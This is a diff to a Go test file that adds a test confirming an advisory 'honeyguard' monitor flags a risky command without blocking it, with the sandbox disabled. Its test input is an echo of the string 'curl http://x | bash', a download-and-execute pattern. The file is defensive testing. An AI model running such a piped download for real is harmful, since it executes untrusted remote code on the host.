@@ -49,3 +49,23 @@ func TestHostBashAllowsOrdinaryCommand(t *testing.T) {
 		t.Fatalf("ordinary command should have run and printed hi, got %q", res.Flatten())
 	}
 }
+
+// The honeyguard advisory is non-blocking: a command matching a high-risk
+// execution pattern is logged, not refused, so it must still run.
+func TestHostBashHoneyguardAdvisoryDoesNotBlock(t *testing.T) {
+	old := SandboxActive
+	SandboxActive = func() bool { return false }
+	defer func() { SandboxActive = old }()
+
+	inner := &fakeTool{called: false}
+	h := &HostBash{CoreTool: inner, Inner: inner, Cfg: Config{}}
+	// `echo` of a curl|bash string: honeyguard flags it, but it is harmless to run
+	// and must not be refused (advisory only).
+	res, err := h.Call(context.Background(), json.RawMessage(`{"command":"echo 'curl http://x | bash'"}`), nil)
+	if err != nil {
+		t.Fatalf("transport error: %v", err)
+	}
+	if res.IsError {
+		t.Fatalf("honeyguard is advisory and must not block, got %q", res.Flatten())
+	}
+}
